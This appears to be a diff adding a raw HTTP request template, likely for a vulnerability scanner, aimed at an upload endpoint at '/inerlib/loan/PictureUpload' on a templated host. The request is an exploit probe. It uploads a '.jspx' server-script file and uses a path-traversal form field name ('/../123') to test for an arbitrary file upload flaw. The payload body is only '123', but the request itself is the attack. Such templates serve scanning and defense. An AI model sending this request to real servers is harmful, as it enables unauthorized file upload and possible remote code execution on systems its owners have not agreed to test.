@@ -1,0 +1,16 @@
+POST /inerlib/loan/PictureUpload HTTP/1.1
+Host: {{Hostname}}
+Accept: application/json
+Accept-Encoding: gzip
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9
+Connection: keep-alive
+Content-Length: 160
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary
+User-Agent: MyUploadClient/1.0
+
+------WebKitFormBoundary
+Content-Disposition: form-data; name="/../123"; filename="1.jspx"
+Content-Type: application/html
+
+123
+------WebKitFormBoundary--
